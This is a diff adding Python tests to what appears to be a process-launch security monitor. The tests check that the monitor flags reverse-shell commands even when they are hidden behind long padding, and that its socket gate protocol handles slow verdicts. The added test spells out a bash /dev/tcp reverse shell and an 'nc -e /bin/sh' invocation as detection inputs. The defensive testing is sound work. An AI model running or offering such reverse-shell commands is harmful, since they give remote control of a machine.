@@ -295,3 +295,39 @@ def test_variables_that_make_a_program_run_a_file_first(guardian: Guardian) -> N
         Path(folder, "json.py").touch()  # takes the place of Python's own module
         assert rules("python3.14", PYTHONPATH=folder) == ["LIBRARY_SHADOWED_FROM_TEMP"]
     assert rules("bash", BASH_ENV="/usr/share/lmod/lmod/init/bash") == []
+
+
+def test_padding_does_not_hide_a_command(guardian: Guardian) -> None:
+    shell = "bash -i >& /dev/" + "tcp/127.0.0.1/9 0>&1"
+    for junk in (": " + "x" * 9000 + "; ", "true; " * 3000, "echo hello\n" * 9000):
+        for text in (junk + shell, junk + shell + "; " + junk[:20000]):
+            started = time.monotonic()
+            verdict = guardian.judge_start(ask(["bash", "-c", text], "/usr/bin/bash"))
+            assert verdict is not None and verdict.score >= 90, junk[:20]
+            assert time.monotonic() - started < 3
+    verdict = guardian.judge_start(ask(["nc", *["-v"] * 400, "-e", "/bin/sh", "h", "9"],
+                                       "/usr/bin/ncat"))
+    assert verdict is not None and verdict.score >= 90
+
+
+def test_a_slow_judgement_asks_the_gate_for_more_time(tmp_path: Path) -> None:
+    server = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    server.bind(str(tmp_path / "gate.sock"))
+    server.listen(1)
+    server.settimeout(5)
+
+    def slowly(_request: Request) -> None:
+        time.sleep(0.6)
+
+    client = GateClient(slowly, tmp_path / "gate.sock")
+    client.start()
+    link, _ = server.accept()
+    link.settimeout(5)
+    link.sendall(b'{"id": 3, "pid": 1, "ppid": 1, "uid": 1000, "argv": ["id"]}\n')
+    got = b""
+    while got.count(b"\n") < 2:
+        got += link.recv(4096)
+    assert [json.loads(x)["do"] for x in got.splitlines()] == ["wait", "allow"]
+    client.close()
+    link.close()
+    server.close()
